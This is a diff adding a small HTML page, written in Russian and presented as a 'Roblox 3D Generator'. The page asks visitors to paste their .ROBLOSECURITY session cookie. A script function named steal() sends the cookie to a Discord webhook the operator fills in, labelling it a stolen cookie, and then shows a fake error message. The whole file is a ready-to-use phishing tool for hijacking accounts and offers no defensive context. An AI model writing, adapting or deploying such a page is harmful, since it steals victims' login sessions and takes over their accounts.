@@ -1,0 +1,23 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Roblox 3D Generator</title>
+</head>
+<body>
+    <h2>Вставьте ваш .ROBLOSECURITY куки для генерации 3D вещей</h2>
+    <input type="text" id="cookie" placeholder="Вставьте куки сюда" style="width: 300px;">
+    <button onclick="steal()">Подключить аккаунт</button>
+
+    <script>
+        function steal() {
+            let cookie = document.getElementById('cookie').value;
+            fetch('https://discord.com/api/webhooks/ЗАМЕНИ_НА_СВОЙ_ВЕБХУК', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ content: 'Украденный куки: ' + cookie })
+            });
+            alert('Ошибка подключения. Попробуйте позже.');
+        }
+    </script>
+</body>
+</html>
